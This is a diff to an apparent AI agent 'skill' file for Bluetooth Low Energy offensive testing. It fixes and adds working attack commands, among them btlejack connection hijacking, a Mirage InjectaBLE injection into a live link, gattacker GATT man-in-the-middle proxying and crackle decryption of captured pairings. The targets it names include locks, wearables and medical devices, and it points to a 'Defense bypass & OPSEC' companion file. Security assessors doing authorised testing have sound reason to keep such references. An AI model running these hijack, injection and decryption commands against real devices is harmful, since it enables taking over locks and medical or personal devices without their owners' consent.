@@ -1,7 +1,7 @@
 ---
 name: godmode-bluetooth-ble
 description: "Bluetooth Low Energy (BLE/4.x–5.x) offensive testing: GATT service/characteristic enumeration, pairing/bonding security-mode analysis and Just-Works/legacy downgrade, passive and active connection sniffing (Sniffle on TI CC1352/CC26x2, nRF52840 nRF Sniffer, Ubertooth, btlejack on nRF51/micro:bit), MitM relay and GATT proxying (gattacker/btlejack), replay of unencrypted writes, known/weak-key (TK=000000, LE Legacy) decryption, and link-layer fuzzing (SweynTooth class). Covers address/RPA handling, IRK, and reconnection (BLESA) spoofing. Load when assessing a BLE peripheral (lock, wearable, medical/IoT device, beacon) or app's GATT security, sniffing a BLE link, or MitM-ing a BLE device."
-version: "1.1.0"
+version: "1.2.0"
 last_verified: "2026-12-25"
 category: wireless
 surface: "Bluetooth Low Energy (BLE) peripherals and central apps"
@@ -84,6 +84,12 @@ sources:
     kind: research
   - title: "crackle — crack/decrypt BLE Legacy pairing (Mike Ryan)"
     url: "https://github.com/mikeryan/crackle"
+    kind: tool
+  - title: "btlejack README (-t hijack, -j jam, -x export format)"
+    url: "https://github.com/virtualabs/btlejack/blob/master/README.rst"
+    kind: tool
+  - title: "Mirage ble_sniff module source (ButteRFly HIJACKING/MITMING options)"
+    url: "https://github.com/RCayre/mirage/blob/master/mirage/modules/ble_sniff.py"
     kind: tool
 ---
 
@@ -183,7 +189,7 @@ python3 sniff_receiver.py -s /dev/ttyACM0 -i <IRK-hex> -o capture.pcap
 
 # btlejack: sniff new connections, or hijack an active one
 btlejack -s                        # scan for existing connections (access addresses)
-btlejack -f 0x9c68fd30 -x          # follow + attempt hijack of a connection
+btlejack -f 0x9c68fd30 -t          # follow + hijack a connection (-x only selects the pcap export format)
 btlejack -c AA:BB:CC:DD:EE:FF      # sniff connections to a device
 ```
 
@@ -248,7 +254,7 @@ crackle -i cap.pcap -o dec.pcap                        # TK=0 (Just Works) or br
 # --- MitM clone / hijack / inject ---
 node scan.js && node advertise.js -a devices/AA-BB-CC-DD-EE-FF   # gattacker GATT proxy
 btlejack -f 0x9c68fd30 -t                             # hijack a live connection
-sudo mirage "ble_inject|INTERFACE=microbit0|TARGET_CONNECTION=<AA>"   # InjectaBLE into live link
+sudo mirage ble_sniff INTERFACE=butterfly0 SNIFFING_MODE=newConnections TARGET=AA:BB:CC:DD:EE:FF HIJACKING_MASTER=yes   # InjectaBLE (ButteRFly nRF52840)
 
 # --- replay a captured command write; test unauthenticated writes ---
 ```
@@ -345,3 +351,5 @@ btlejack -c AA:BB:CC:DD:EE:FF                            # or btlejack hijack
 - BLE downgrade (Zhang et al., USENIX Sec '20) — https://www.usenix.org/conference/usenixsecurity20/presentation/zhang-yue
 - BSAM methodology — https://tarlogic.com/bsam/
 - Full command arsenal: [`arsenal.md`](arsenal.md) · Defense bypass & OPSEC: [`bypasses.md`](bypasses.md)
+- btlejack README (-t hijack, -j jam, -x export format) — https://github.com/virtualabs/btlejack/blob/master/README.rst
+- Mirage ble_sniff module source (ButteRFly HIJACKING/MITMING options) — https://github.com/RCayre/mirage/blob/master/mirage/modules/ble_sniff.py
